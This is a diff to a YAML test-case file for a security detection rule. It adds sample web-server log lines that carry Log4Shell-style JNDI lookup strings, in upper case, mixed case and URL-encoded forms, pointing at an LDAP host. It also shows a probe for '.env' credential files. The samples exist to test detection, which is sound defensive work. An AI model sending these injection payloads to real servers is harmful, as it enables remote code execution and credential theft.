@@ -101,6 +101,17 @@ cases:
     event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET / HTTP/1.1\" 200 612 \"-\" \"${${lower:j}ndi:ldap://198.51.100.12/a}\""
     rules:
       - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "JNDI lookup in upper case in the user agent"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET / HTTP/1.1\" 200 612 \"-\" \"${JNDI:ldap://198.51.100.12:1389/a}\""
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "JNDI lookup in mixed case, URL-encoded in the query"
+    event: "198.51.100.12 - - [20/Dec/2026:10:15:30 +0000] \"GET /?x=%24%7bjNdI%3Aldap%3A%2F%2F198.51.100.12%2Fa%7d HTTP/1.1\" 200 612 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules:
+      - "JNDI lookup string in an HTTP request - {{source.address}}"
+  - name: "dollar sign and the word jndi without a lookup"
+    event: "198.51.100.13 - - [20/Dec/2026:10:15:30 +0000] \"GET /search?q=jndi+tutorial&price=$10 HTTP/1.1\" 200 612 \"-\" \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0\""
+    rules: []
   - name: ".env probe answered 404"
     event: "198.51.100.10 - - [20/Dec/2026:10:15:30 +0000] \"GET /.env HTTP/1.1\" 404 153 \"-\" \"Mozilla/5.0 (compatible; scan)\""
     expect:
